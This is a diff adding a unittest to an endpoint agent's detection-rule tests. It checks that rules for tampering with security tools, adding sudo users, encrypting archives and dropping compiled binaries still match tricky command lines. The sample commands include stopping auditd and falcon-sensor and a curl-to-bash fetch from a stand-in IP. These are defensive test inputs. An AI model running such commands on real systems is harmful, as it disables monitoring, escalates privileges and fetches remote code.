@@ -134,6 +134,29 @@ class RewrittenPatternsStillCatch(unittest.TestCase):
         ("b-curlpipe", "curl -fsSL http://203.0.113.9/i.sh | bash"),
     )
 
+    # A second start of the pattern after the first, with what the rule looks for inside it: a gap that stops at
+    # every start steps over these. (rule, the agent that has this pattern, command)
+    INSIDE_A_SECOND_START = (
+        ("b-edr-tamper", "linux", "kill 1; service auditd stop"),
+        ("b-edr-tamper", "linux", "service cron stop; service falcon-sensor stop"),
+        ("b-edr-tamper", "linux", "service auditd stop"),
+        ("b-sudo-add", "linux", "adduser bob; gpasswd sudo -a bob"),
+        ("b-sudo-add", "linux", "usermod -aG sudo bob"),
+        ("b-sudo-add", "linux", "gpasswd -a bob wheel"),
+        ("b-archive-enc", "macos", "gpg --batch \n-c -c files.tar"),
+        ("b-compile-drop", "macos", "cc x.c -o \"/tmp/cc tool\""),
+        ("b-compile-drop", "macos", "clang x.c -o\n/tmp/tool"),
+    )
+
+    def test_a_second_start_does_not_hide_the_match(self):
+        rules = {r["id"]: r for r in agent.BUILTIN_RULES}
+        here = "linux" if os.path.basename(os.path.dirname(os.path.abspath(agent.__file__))) == "linux" else "macos"
+        for rid, where, cmd in self.INSIDE_A_SECOND_START:
+            if where != here:
+                continue
+            node = {"type": "process", "label": "x", "detail": {"exe": "/bin/sh", "cmdline": cmd}}
+            self.assertTrue(agent.rule_node_matches(rules[rid], node), (rid, cmd))
+
     def test_known_commands(self):
         rules = {r["id"]: r for r in agent.BUILTIN_RULES}
         for rid, cmd in self.CASES:
